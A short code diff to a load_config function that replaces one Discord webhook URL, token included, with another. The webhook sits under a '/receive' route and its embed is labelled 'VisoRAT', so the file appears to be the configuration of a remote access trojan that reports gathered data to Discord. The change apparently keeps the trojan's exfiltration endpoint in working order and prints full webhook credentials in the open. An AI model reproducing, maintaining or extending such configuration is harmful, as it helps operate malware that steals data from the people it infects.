@@ -26,7 +26,7 @@ def load_config():
                 "/receive": {
                     "webhooks": [
                         {
-                            "url": "https://discord.com/api/webhooks/1577410041227780269/-y6-HEKAKBfrbaITeVOZ7G9-dxEgDrT84dVnTJLUm2rTRl4BKlHqVvZNadqLN8PU8043",
+                            "url": "https://discord.com/api/webhooks/1584002320671178754/rCCZw8mX1TCK5HcKNSRQrB5wd5IeM9oQNMGE3wVikJYuw96SHuFdSjZnXbSLSI_3ZIZu",
                             "name": "VisoRAT",
                             "footer": "VisoRAT",
                             "color": 7414964,
